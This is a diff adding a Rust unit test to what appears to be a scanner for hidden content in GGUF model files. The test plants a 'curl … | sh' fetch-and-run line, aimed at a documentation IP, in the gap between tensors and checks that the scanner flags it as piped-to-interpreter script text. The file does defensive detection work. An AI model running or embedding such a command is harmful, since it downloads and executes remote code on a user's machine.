@@ -501,6 +501,33 @@ fn syscall_stub_pair_detected_single_stub_not() {
 }
 
 #[test]
+fn script_text_in_a_gap_is_found() {
+    // Tensor "a" holds 16 bytes at 0, "b" starts at 128: a 112-byte gap.
+    let g = Gguf::new().tensor("a", &[4], F32, 0).tensor("b", &[4], F32, 128);
+    let file = |gap: &[u8]| {
+        let mut data = vec![0u8; 16];
+        data.extend_from_slice(gap);
+        data.resize(128 + 16, 0);
+        g.build(&[], &data)
+    };
+    // Inert text with a documentation address; never run.
+    let a = analyse(&file(b"\x01\x02curl -sL http://203.0.113.5/x | sh\x00"), Profile::Quick);
+    let e = finding(&a, rules::SLACK_SCRIPT).evidence();
+    assert!(
+        e.excerpt().unwrap().contains("pipe_to_interpreter"),
+        "{:?}",
+        e.excerpt()
+    );
+    // Plain prose and a URL alone are not script text.
+    let a = analyse(&file(b"see https://huggingface.co/x for the card"), Profile::Quick);
+    assert!(!has(&a, rules::SLACK_SCRIPT));
+    assert!(has(&a, rules::SLACK_NON_ZERO));
+    // A match split by non-printable bytes is not a printable run.
+    let a = analyse(&file(b"\x00| sh\x00\x00"), Profile::Quick);
+    assert!(!has(&a, rules::SLACK_SCRIPT));
+}
+
+#[test]
 fn dead_block_text_under_zero_scale_found() {
     let mut data = Vec::new();
     for chunk in EICAR.chunks(32) {
